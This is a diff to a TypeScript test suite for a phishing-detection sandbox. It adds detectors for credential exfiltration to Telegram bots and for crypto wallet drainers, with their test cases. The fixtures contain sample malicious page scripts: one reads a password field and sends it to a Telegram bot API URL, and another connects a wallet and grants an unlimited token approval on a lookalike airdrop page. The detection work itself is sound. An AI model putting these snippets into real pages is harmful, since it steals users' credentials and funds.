@@ -19,7 +19,7 @@ import { CaptureResults } from '../src/components/sandbox/CaptureResults';
 import { CaptureView } from '../src/components/sandbox/CaptureView';
 import type { UrlLookup, UrlSignal } from '../shared/types';
 import { EXTRACT_SCRIPT } from '../worker/_lib/pageExtract';
-import { bqlData, extract } from './fixtures/sandbox';
+import { bqlData, extract, inline, pageForm } from './fixtures/sandbox';
 
 function cap(url: string, x: Partial<PageCapture> = {}, page: Partial<PageContent> = {}): PageCapture {
   const host = new URL(url).hostname;
@@ -281,8 +281,8 @@ describe('conclusive tier: regression', () => {
     assert.equal(validCombination({ technique: 'device-code', conclusive: true, signals: [] })?.conclusive, false);
   });
 
-  it('the conclusive list is tiny and hard-coded: the device-code lure and the credential-harvesting page', () => {
-    assert.deepEqual(Object.keys(CONCLUSIVE_TECHNIQUES), ['device-code', 'credential-harvest']);
+  it('the conclusive list is tiny and hard-coded: device code, credential harvesting, Telegram exfiltration, wallet drainer', () => {
+    assert.deepEqual(Object.keys(CONCLUSIVE_TECHNIQUES), ['device-code', 'credential-harvest', 'telegram-exfil', 'wallet-drainer']);
     assert.equal(conclusiveId('device-code'), 'sandbox-conclusive-device-code');
   });
 
@@ -400,5 +400,83 @@ describe('conclusive tier: the quoted-text extraction fields', () => {
   it('the extraction script collects them only from visible code, pre and quotation elements', () => {
     assert.match(EXTRACT_SCRIPT, /pre,code,blockquote,q,kbd,samp,tt/);
     assert.match(EXTRACT_SCRIPT, /out\.page\.quotedCodes/);
+  });
+});
+
+/* ---------------------------------------------------------------- Telegram exfiltration and wallet drainer */
+
+const TG = '1234567890:AAEexampleexampleexampleexampleexam';
+const TG_SECRET = TG.split(':')[1];
+const conclusiveOfPage = (c: PageCapture, scripts: Parameters<typeof analyzePage>[1] = []) => analyzePage(c, scripts).signals;
+
+describe('conclusive tier: credential exfiltration to a Telegram bot', () => {
+  const kit = inline(`document.querySelector('form').onsubmit = e => { e.preventDefault(); const p = document.querySelector('#pass').value; fetch('https://api.telegram.org/bot${TG}/sendMessage?chat_id=1&text=' + p); };`);
+
+  it('a password field whose script reads it and names a bot with its token is conclusive, with the token removed', () => {
+    const c = cap('https://secure-docs.example.net/login', { forms: [pageForm({ actionUrl: 'https://secure-docs.example.net/login', actionHost: 'secure-docs.example.net' })] });
+    const s = conclusiveOfPage(c, [kit]);
+    const hit = s.find((x) => x.id === conclusiveId('telegram-exfil'));
+    assert.ok(hit, s.map((x) => x.id).join());
+    assert.equal(hit!.severity, 'critical');
+    assert.ok(isConclusiveSignal(hit!));
+    assert.equal(assessUrl(s, 0, 0).verdict, 'malicious');
+    assert.ok(!JSON.stringify(s).includes(TG_SECRET), 'the bot token never reaches a finding');
+  });
+
+  it('an orphan password field and a bot built by concatenation in an unrelated script is conclusive too', () => {
+    const c = cap('https://x.example.net/', { forms: [pageForm({ real: false, actionUrl: null, actionHost: null })] });
+    const s = conclusiveOfPage(c, [inline(`const t = '${TG}'; fetch('https://api.telegram.org/bot' + t + '/sendMessage', { method: 'POST', body: data });`)]);
+    assert.ok(s.some((x) => x.id === conclusiveId('telegram-exfil')));
+  });
+
+  it('a password form posting to its own site on a page with a support-bot script is only partial', () => {
+    const c = cap('https://shop.example.net/login', { forms: [pageForm({ actionUrl: 'https://shop.example.net/login', actionHost: 'shop.example.net' })] });
+    const s = conclusiveOfPage(c, [inline(`fetch('https://api.telegram.org/bot${TG}/sendMessage', { method: 'POST', body: JSON.stringify({ text: 'new visitor' }) })`)]);
+    assert.ok(!s.some((x) => x.id === conclusiveId('telegram-exfil')));
+    const partial = s.find((x) => x.id === 'sandbox-partial-telegram-exfil');
+    assert.deepEqual(partial?.combination?.missing, ['C']);
+    assert.notEqual(assessUrl(s, 0, 0).verdict, 'malicious');
+  });
+
+  it('a Telegram bot tutorial (no credential field) reports nothing in the tier', () => {
+    const s = conclusiveOfPage(cap('https://docs.example.org/telegram-bots', { text: 'Call https://api.telegram.org/bot<token>/getMe' }), [inline(`// curl https://api.telegram.org/bot${TG}/getMe`)]);
+    assert.ok(!s.some((x) => /telegram-exfil/.test(x.id)));
+  });
+
+  it('a forged combination without the token signal is rejected', () => {
+    const forged = { technique: 'telegram-exfil', conclusive: true, signals: [{ key: 'A', matched: true, evidence: 'password field' }, { key: 'C', matched: true, evidence: 'orphan' }] };
+    assert.equal(validCombination(forged)?.conclusive, false);
+    const sig: UrlSignal = { id: conclusiveId('telegram-exfil'), severity: 'critical', source: 'sandbox', title: 'x', combination: forged as never };
+    assert.equal(isConclusiveSignal(sig), false);
+  });
+});
+
+describe('conclusive tier: crypto wallet drainer', () => {
+  const drainer = inline(`await ethereum.request({ method: 'eth_requestAccounts' }); await token.approve(spender, ethers.MaxUint256);`);
+  const lure = (x: Partial<PageCapture> = {}, page: Partial<PageContent> = {}) => cap('https://uniswap-airdrop.example.net/', { title: 'Uniswap | Claim', text: 'Connect your wallet to claim your rewards before the snapshot.', ...x }, page);
+
+  it('approval + connect + an unquoted claim lure + a crypto brand on a foreign host is conclusive', () => {
+    const s = conclusiveOfPage(lure(), [drainer]);
+    const hit = s.find((x) => x.id === conclusiveId('wallet-drainer'));
+    assert.ok(hit, s.map((x) => x.id).join());
+    assert.equal(assessUrl(s, 0, 0).verdict, 'malicious');
+    assert.equal(hit!.combination!.signals.length, 4);
+  });
+
+  it('the real dApp on its own domain reports nothing in the tier', () => {
+    const s = conclusiveOfPage(cap('https://app.uniswap.org/swap', { title: 'Uniswap Interface', text: 'Swap anytime, anywhere.' }), [drainer]);
+    assert.ok(!s.some((x) => /wallet-drainer/.test(x.id) && x.combination));
+  });
+
+  it('a security blog quoting the lure stays partial (C excluded), not malicious', () => {
+    const quoted = 'Connect your wallet to claim your rewards';
+    const s = conclusiveOfPage(lure({ text: `Researchers saw pages saying “${quoted}” before draining wallets.` }, { quoted: [quoted] }), [drainer]);
+    assert.ok(!s.some((x) => x.id === conclusiveId('wallet-drainer')));
+    assert.deepEqual(s.find((x) => x.id === 'sandbox-partial-wallet-drainer')?.combination?.missing, ['C']);
+  });
+
+  it('a forged four-signal record with an empty evidence line is rejected', () => {
+    const forged = { technique: 'wallet-drainer', signals: ['A', 'B', 'C', 'D'].map((key) => ({ key, matched: true, evidence: key === 'D' ? '' : 'x' })) };
+    assert.equal(validCombination(forged)?.conclusive, false);
   });
 });
